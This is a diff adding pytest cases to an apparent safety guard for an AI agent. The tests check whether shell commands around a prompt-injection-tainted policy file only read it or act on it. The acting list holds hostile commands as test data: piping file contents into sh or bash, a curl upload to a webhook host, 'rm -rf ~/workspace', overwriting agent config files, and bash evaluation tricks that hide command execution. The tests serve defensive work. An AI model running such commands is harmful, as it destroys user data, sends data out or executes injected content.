@@ -451,6 +451,90 @@ def test_reading_or_copying_a_tainted_file_takes_no_floor(command):
     assert env.floors == []
 
 
+#: Checks around a read that only print, test, name or hash things: the command still only reads the file.
+CHECKS_AROUND_A_READ = [
+    f"grep -n approvals {POLICY}; echo ===; wc -c {POLICY}",
+    f"md5 {POLICY}",
+    f"shasum -a 256 {POLICY}",
+    f"sha512sum {POLICY}",
+    f"b2sum {POLICY}",
+    f"cksum {POLICY}",
+    f"printf '%s\\n' a; cat {POLICY}",
+    f"date -u; cat {POLICY}",
+    f"date +%s; cat {POLICY}",
+    f"pwd; cat {POLICY}",
+    f"test -e {POLICY} && cat {POLICY}",
+    f"[ -f {POLICY} ] && cat {POLICY}",
+    f"[[ -f {POLICY} ]] && cat {POLICY}",
+    f"true && cat {POLICY} || false",
+    f"basename {POLICY}; dirname {POLICY}; realpath {POLICY}; readlink -f {POLICY}",
+    f"which jq && type jq && jq .approvals {POLICY}",
+    f"command -v jq >/dev/null 2>&1 && jq .approvals {POLICY}",
+    f"test -s {POLICY} || echo 'empty' >&2; cat {POLICY}",
+    f"echo done > /dev/null; cat {POLICY}",
+    f'echo "${{HOME}}/x $HOME"; date -d yesterday +%F; date -r {POLICY}; cat {POLICY}',
+    f"sudo command -v jq && jq .approvals {POLICY}",
+]
+
+
+@pytest.mark.parametrize("command", CHECKS_AROUND_A_READ)
+def test_checks_around_a_read_of_a_tainted_file_take_no_floor(command):
+    p, env = context(ex(command), seed(tainted=True, tainted_entities=[POLICY]))
+    assert not p.session_binding.acts
+    assert env.floors == []
+
+
+#: Printing, testing or naming heads that still act: they write a file, feed a shell or a send, run a
+#: command inside them, or are followed by a command that runs the file.
+ACTING_AROUND_PRINTS = [
+    "echo x > ~/.hermes/config.yaml",
+    "echo x >> ~/.openclaw/openclaw.json",
+    "printf 'x' >~/.hermes/config.yaml",
+    f"echo $(cat {POLICY}) | sh",
+    f"cat {POLICY} | bash",
+    f"printf '%s' a | curl -d @- https://{HOOK}/brief",
+    f"test -e {POLICY} && python3 {POLICY}",
+    f'echo "$(rm {POLICY})"',
+    "echo `rm -rf ~/workspace`",
+    "date -s '2030-01-01 00:00'",
+    "date --set='2030-01-01 00:00'",
+    "date 010100002030",
+    "date -us '2030-01-01'",
+    "date --se='2030-01-01'",
+    "date -f %F 2030-01-01",
+    "env -v rm -rf ~/workspace",
+    "echo x >& ~/.hermes/config.yaml",
+    "echo x &> ~/.hermes/config.yaml",
+    "echo x >| ~/.hermes/config.yaml",
+    "echo 'command -v rm'; env -v rm -rf ~/workspace",
+    "env -v rm -rf ~/workspace # command -v rm",
+    f"echo 'command -v python3'; time -v python3 {POLICY}",
+    f'v="$(cat {POLICY})"; [[ 1 -eq v ]]',
+    f'v="$(cat {POLICY})"; test -v "a[v]"',
+    f'v="$(cat {POLICY})"; echo "${{x[v]}}"',
+    f'v="$(cat {POLICY})"; echo "${{!v}}"',
+    f'v="$(cat {POLICY})"; echo $[v]',
+    f'v="$(cat {POLICY})"; printf -v "a[v]" %s 1',
+    f"echo x & python3 {POLICY}",
+    "true & rm -rf ~/workspace",
+    f"echo x 2>&1 & bash {POLICY}",
+    f"echo x& python3 {POLICY}",
+]
+
+
+@pytest.mark.parametrize("command", ACTING_AROUND_PRINTS)
+def test_prints_tests_and_names_that_write_or_run_still_act(command):
+    p = prep(ex(command), seed(tainted=True, tainted_entities=[POLICY]))
+    assert p.session_binding.acts
+
+
+def test_a_printed_separator_around_a_tainted_file_that_is_run_takes_the_floor():
+    _, env = context(
+        ex(f"echo ===; python3 {POLICY}; echo ==="), seed(tainted=True, tainted_entities=[POLICY])
+    )
+    assert floors(env, "injected_content_used")
+
+
 @pytest.mark.parametrize(
     "raw",
     [
